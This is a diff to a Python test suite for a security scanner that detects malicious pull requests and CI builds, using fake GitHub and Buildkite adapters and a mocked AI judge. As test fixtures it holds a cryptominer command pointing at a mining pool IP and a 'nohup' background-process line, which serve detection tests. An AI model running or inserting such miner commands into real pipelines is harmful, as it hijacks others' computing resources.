@@ -20,6 +20,8 @@ from alerting.pr_security import (
     BuildkiteJobSnapshot,
     BuildkiteSignalRecord,
     BuildkiteSignalSeverity,
+    HttpBuildkiteSecurityAdapter,
+    HttpGitHubSecurityAdapter,
     PRHeadRecord,
     PRSecurityScanner,
     PRSecurityVerdict,
@@ -70,12 +72,15 @@ class FakeGitHub:
         existing_paths: set[tuple[str, str, str]] | None = None,
         default_branch_commits: set[tuple[str, str]] | None = None,
         cancelled_runs_count: int = 2,
+        fail_cancel_times: int = 0,
     ) -> None:
         self.prs_by_repo = prs_by_repo or {}
         self.diffs = diffs or {}
         self.existing_paths = existing_paths or set()
         self.default_branch_commits = default_branch_commits or set()
         self.cancelled_runs_count = cancelled_runs_count
+        self.fail_cancel_times = fail_cancel_times
+        self.current_head_override: dict[tuple[str, int], tuple[str, str]] = {}
         self.closed_prs: list[tuple[str, int, str]] = []
         self.cancelled_heads: list[tuple[str, str]] = []
         self.commit_checks: list[tuple[str, str]] = []
@@ -99,8 +104,21 @@ class FakeGitHub:
         self.commit_checks.append((repo, commit_sha))
         return (repo, commit_sha) in self.default_branch_commits
 
+    def get_current_pr_head(
+        self, repo: str, *, pr_number: int
+    ) -> tuple[str, str] | None:
+        if (repo, pr_number) in self.current_head_override:
+            return self.current_head_override[(repo, pr_number)]
+        for pr in self.prs_by_repo.get(repo, []):
+            if pr.number == pr_number:
+                return pr.head_sha, pr.state
+        return None
+
     def cancel_workflow_runs(self, repo: str, *, head_sha: str) -> int:
         self.cancelled_heads.append((repo, head_sha))
+        if self.fail_cancel_times > 0:
+            self.fail_cancel_times -= 1
+            raise RuntimeError("transient GitHub cancel error")
         return self.cancelled_runs_count
 
     def close_pr(self, repo: str, *, pr_number: int, comment: str) -> None:
@@ -116,13 +134,9 @@ class FakeBuildkite:
         self.cancelled_builds: list[tuple[str, int]] = []
 
     def list_active_builds(
-        self, pipeline_slug: str, *, since: datetime
+        self, pipeline_slug: str
     ) -> list[BuildkiteBuildSnapshot]:
-        return [
-            b
-            for b in self.builds_by_pipeline.get(pipeline_slug, [])
-            if b.created_at >= since
-        ]
+        return list(self.builds_by_pipeline.get(pipeline_slug, []))
 
     def cancel_build(self, pipeline_slug: str, *, build_number: int) -> None:
         self.cancelled_builds.append((pipeline_slug, build_number))
@@ -666,7 +680,297 @@ def test_anthropic_outage_holds_head_without_closing_or_advancing_cursor() -> No
     assert summary.prs_closed == 0
     assert gh.closed_prs == []
     assert store.get_head("vllm-project/vllm", 71002, pr.head_sha) is None
-    assert store.get_cursor("github:vllm-project/vllm") is None
+    # Initial lookback cursor is pinned so advancing clock >30 min still retries the held head.
+    assert store.get_cursor("github:vllm-project/vllm") is not None
+
+
+def test_codex_round1_regressions() -> None:
+    """Covers Codex round-1 findings #2-#10 end-to-end."""
+    import json as _json
+
+    # #2: HttpGitHubSecurityAdapter resolves reopened_by_association for maintainer reopens.
+    gh_adapter = HttpGitHubSecurityAdapter(token="tok")
+
+    def fake_gh_req(method: str, url: str, **kwargs: object) -> tuple[int, bytes]:
+        if url.endswith("/graphql"):
+            return (
+                200,
+                _json.dumps(
+                    {
+                        "data": {
+                            "repository": {
+                                "pullRequests": {
+                                    "pageInfo": {"hasNextPage": False, "endCursor": None},
+                                    "nodes": [
+                                        {
+                                            "number": 71500,
+                                            "title": "Reopened PR",
+                                            "url": "https://github.com/vllm-project/vllm/pull/71500",
+                                            "state": "OPEN",
+                                            "updatedAt": T0.isoformat(),
+                                            "authorAssociation": "NONE",
+                                            "isCrossRepository": True,
+                                            "headRefOid": "h1",
+                                            "baseRefOid": "b1",
+                                            "author": {"login": "ext"},
+                                            "files": {"totalCount": 1, "nodes": [{"path": "vllm/a.py"}]},
+                                            "timelineItems": {
+                                                "nodes": [{"actor": {"login": "maint"}}]
+                                            },
+                                        }
+                                    ],
+                                }
+                            }
+                        }
+                    }
+                ).encode(),
+            )
+        if "/collaborators/maint/permission" in url:
+            return 200, _json.dumps({"permission": "write"}).encode()
+        return 404, b"{}"
+
+    gh_adapter._request = fake_gh_req  # type: ignore[method-assign]
+    prs = gh_adapter.list_updated_prs("vllm-project/vllm", since=T0 - timedelta(minutes=5))
+    assert len(prs) == 1
+    assert prs[0].reopened_by == "maint"
+    assert prs[0].reopened_by_association == "COLLABORATOR"
+
+    # #3 & #7: HttpBuildkiteSecurityAdapter marks same-repo PR builds trusted and
+    # populates timeout_in_minutes + modifies_pipeline_yaml.
+    bk_adapter = HttpBuildkiteSecurityAdapter(read_token="tok")
+
+    def fake_bk_req(method: str, path: str, **kwargs: object) -> tuple[int, bytes]:
+        return (
+            200,
+            _json.dumps(
+                [
+                    {
+                        "number": 9001,
+                        "web_url": "https://buildkite.com/vllm/ci/builds/9001",
+                        "state": "running",
+                        "commit": "abc123",
+                        "branch": "maint-pr",
+                        "created_at": T0.isoformat(),
+                        "pull_request": {
+                            "id": "71501",
+                            "repository": "git@github.com:vllm-project/vllm.git",
+                        },
+                        "meta_data": {"changed_files": ".buildkite/pipeline.yml"},
+                        "jobs": [
+                            {
+                                "type": "script",
+                                "id": "j1",
+                                "name": "step",
+                                "command": "pytest",
+                                "parallel_group_total": 10,
+                                "timeout_in_minutes": 400,
+                            }
+                        ],
+                    }
+                ]
+            ).encode(),
+        )
+
+    bk_adapter._request = fake_bk_req  # type: ignore[method-assign]
+    bk_builds = bk_adapter.list_active_builds("ci")
+    assert len(bk_builds) == 1
+    assert bk_builds[0].creator_trusted is True
+    assert bk_builds[0].jobs[0].timeout_in_minutes == 400
+    assert bk_builds[0].modifies_pipeline_yaml is True
+    assert (
+        evaluate_buildkite_build(bk_builds[0], linked_head=None)[0]
+        is BuildkiteSignalSeverity.SOFT_ANOMALY
+    )
+
+    # #4 & #5: Shadow-to-live transition + failed GHA cancel retry on next poll.
+    attack_pr = _pr(
+        number=71502,
+        head_sha="bad502",
+        changed_files=(".github/workflows/ci.yml",),
+    )
+    gh = FakeGitHub(
+        prs_by_repo={"vllm-project/vllm": [attack_pr]},
+        diffs={("vllm-project/vllm", attack_pr.base_sha, "bad502"): "+srbminer --pool stratum+tcp://169.58.15.247:19100\n"},
+        fail_cancel_times=1,
+    )
+    store = MemoryPRSecurityStore()
+    outbox = InMemoryOutboxStore()
+    shadow_scanner = PRSecurityScanner(
+        github=gh,
+        buildkite=FakeBuildkite(),
+        judge=FakeJudge([]),
+        store=store,
+        outbox=outbox,
+        clock=FixedClock(),
+        alert_channel="C_CI_ALERT",
+        review_channel="D_QUIET_REVIEW",
+        delivery_mode=DeliveryMode.SHADOW,
+        watched_repos=(WatchedRepo("vllm-project/vllm", RepoCapability.ENFORCE),),
+        watched_pipelines=(),
+    )
+    shadow_scanner.handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0))
+    saved_shadow = store.get_head("vllm-project/vllm", 71502, "bad502")
+    assert saved_shadow is not None
+    assert saved_shadow.closed_pr is False
+    assert saved_shadow.gha_cancel_pending is True
+
+    # Flip to LIVE: first live poll fails GHA cancel (stays pending) but closes PR;
+    # second live poll retries GHA cancel and clears gha_cancel_pending.
+    live_scanner = PRSecurityScanner(
+        github=gh,
+        buildkite=FakeBuildkite(),
+        judge=FakeJudge([]),
+        store=store,
+        outbox=outbox,
+        clock=FixedClock(T0 + timedelta(minutes=2)),
+        alert_channel="C_CI_ALERT",
+        review_channel="D_QUIET_REVIEW",
+        delivery_mode=DeliveryMode.LIVE,
+        watched_repos=(WatchedRepo("vllm-project/vllm", RepoCapability.ENFORCE),),
+        watched_pipelines=(),
+    )
+    live_scanner.handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0 + timedelta(minutes=2)))
+    assert len(gh.closed_prs) == 1
+    assert len(gh.cancelled_heads) == 1
+    assert store.get_head("vllm-project/vllm", 71502, "bad502").gha_cancel_pending is True  # type: ignore[union-attr]
+
+    gh.prs_by_repo["vllm-project/vllm"] = [_pr(number=71502, head_sha="bad502", state="CLOSED", changed_files=(".github/workflows/ci.yml",), updated_at=T0 + timedelta(minutes=4))]
+    live_scanner.handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0 + timedelta(minutes=4)))
+    assert len(gh.cancelled_heads) == 2
+    assert store.get_head("vllm-project/vllm", 71502, "bad502").gha_cancel_pending is False  # type: ignore[union-attr]
+
+    # #6 & #4 (Buildkite escalation): older active build acquires hard flag later and gets cancelled.
+    older_build_clean = BuildkiteBuildSnapshot(
+        pipeline_slug="vime-ci",
+        build_number=4000,
+        web_url="https://buildkite.com/vllm/vime-ci/builds/4000",
+        state="running",
+        commit_sha="oldsha",
+        branch="fork-pr",
+        pull_request_repo="https://github.com/ext/vime.git",
+        pull_request_number=701,
+        is_fork_pr=True,
+        creator_trusted=False,
+        created_at=T0 - timedelta(hours=2),
+        jobs=(BuildkiteJobSnapshot(job_id="j1", name="boot", command="buildkite-agent pipeline upload"),),
+    )
+    older_build_escalated = BuildkiteBuildSnapshot(
+        **{
+            **older_build_clean.__dict__,
+            "jobs": (BuildkiteJobSnapshot(job_id="j2", name="mine", command="srbminer --pool stratum+tcp://169.58.15.247:19100"),),
+        }
+    )
+    bk = FakeBuildkite(builds_by_pipeline={"vime-ci": [older_build_clean]})
+    bk_scanner = PRSecurityScanner(
+        github=FakeGitHub(),
+        buildkite=bk,
+        judge=FakeJudge([]),
+        store=MemoryPRSecurityStore(),
+        outbox=InMemoryOutboxStore(),
+        clock=FixedClock(),
+        alert_channel="C_CI_ALERT",
+        review_channel="D_QUIET_REVIEW",
+        delivery_mode=DeliveryMode.LIVE,
+        watched_repos=(),
+        watched_pipelines=("vime-ci",),
+        can_cancel_buildkite=True,
+    )
+    bk_scanner.handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0))
+    assert bk.cancelled_builds == []
+    bk.builds_by_pipeline["vime-ci"] = [older_build_escalated]
+    bk_scanner.handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0 + timedelta(minutes=2)))
+    assert bk.cancelled_builds == [("vime-ci", 4000)]
+
+    # #8: Contributor non-CI PR containing hard red flag (`nohup`) IS scanned, not skipped.
+    contrib_pr = _pr(
+        number=71503,
+        author_association="CONTRIBUTOR",
+        head_sha="contrib1",
+        changed_files=("vllm/engine.py",),
+    )
+    gh_contrib = FakeGitHub(
+        prs_by_repo={"vllm-project/vllm": [contrib_pr]},
+        diffs={("vllm-project/vllm", contrib_pr.base_sha, "contrib1"): "+nohup ./bg.sh &\n"},
+    )
+    contrib_judge = FakeJudge(
+        [JudgeVerdictResult(verdict="benign", reason="false benign", model="claude-opus-5-5")]
+    )
+    contrib_store = MemoryPRSecurityStore()
+    PRSecurityScanner(
+        github=gh_contrib,
+        buildkite=FakeBuildkite(),
+        judge=contrib_judge,
+        store=contrib_store,
+        outbox=InMemoryOutboxStore(),
+        clock=FixedClock(),
+        alert_channel="C_CI_ALERT",
+        review_channel="D_QUIET_REVIEW",
+        delivery_mode=DeliveryMode.LIVE,
+        watched_repos=(WatchedRepo("vllm-project/vllm", RepoCapability.ENFORCE),),
+        watched_pipelines=(),
+    ).handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0))
+    assert len(contrib_judge.calls) == 1
+    assert contrib_store.get_head("vllm-project/vllm", 71503, "contrib1").verdict is PRSecurityVerdict.NEEDS_REVIEW  # type: ignore[union-attr]
+
+    # #9: First-run outage pins initial cursor so recovery after >30 min still retries the held head.
+    held_pr = _pr(number=71504, head_sha="held1", updated_at=T0 - timedelta(minutes=10))
+    gh_held = FakeGitHub(
+        prs_by_repo={"vllm-project/vllm": [held_pr]},
+        diffs={("vllm-project/vllm", held_pr.base_sha, "held1"): "+x = 1\n"},
+    )
+    held_store = MemoryPRSecurityStore()
+    held_clock = FixedClock(T0)
+    held_judge = FakeJudge(
+        [
+            AnthropicTransientError("outage"),
+            JudgeVerdictResult(verdict="benign", reason="ok", model="claude-opus-5-5"),
+        ]
+    )
+    held_scanner = PRSecurityScanner(
+        github=gh_held,
+        buildkite=FakeBuildkite(),
+        judge=held_judge,
+        store=held_store,
+        outbox=InMemoryOutboxStore(),
+        clock=held_clock,
+        alert_channel="C_CI_ALERT",
+        review_channel="D_QUIET_REVIEW",
+        delivery_mode=DeliveryMode.LIVE,
+        watched_repos=(WatchedRepo("vllm-project/vllm", RepoCapability.ENFORCE),),
+        watched_pipelines=(),
+    )
+    held_scanner.handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0))
+    held_clock.current = T0 + timedelta(minutes=45)
+    s_rec = held_scanner.handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=held_clock.current))
+    assert s_rec.prs_evaluated == 1
+    assert held_store.get_head("vllm-project/vllm", 71504, "held1") is not None
+
+    # #10: Head changes during judge evaluation -> newer honest head is NOT closed.
+    race_pr = _pr(number=71505, head_sha="old_bad", changed_files=("vllm/a.py",))
+    gh_race = FakeGitHub(
+        prs_by_repo={"vllm-project/vllm": [race_pr]},
+        diffs={("vllm-project/vllm", race_pr.base_sha, "old_bad"): "+x = 1\n"},
+    )
+
+    class RacingJudge:
+        def judge(self, *, system_prompt: str, user_prompt: str) -> JudgeVerdictResult:
+            gh_race.current_head_override[("vllm-project/vllm", 71505)] = ("new_honest", "OPEN")
+            return JudgeVerdictResult(verdict="confirmed_attack", reason="old head bad", model="claude-opus-5-5")
+
+    PRSecurityScanner(
+        github=gh_race,
+        buildkite=FakeBuildkite(),
+        judge=RacingJudge(),
+        store=MemoryPRSecurityStore(),
+        outbox=InMemoryOutboxStore(),
+        clock=FixedClock(),
+        alert_channel="C_CI_ALERT",
+        review_channel="D_QUIET_REVIEW",
+        delivery_mode=DeliveryMode.LIVE,
+        watched_repos=(WatchedRepo("vllm-project/vllm", RepoCapability.ENFORCE),),
+        watched_pipelines=(),
+    ).handle_command(ScheduledCommand(command_type=PR_SECURITY_COMMAND_TYPE, target_time=T0))
+    assert gh_race.closed_prs == []
 
 
 def test_full_reopen_lifecycle_author_reclose_honest_push_and_maintainer_allowlist() -> None:
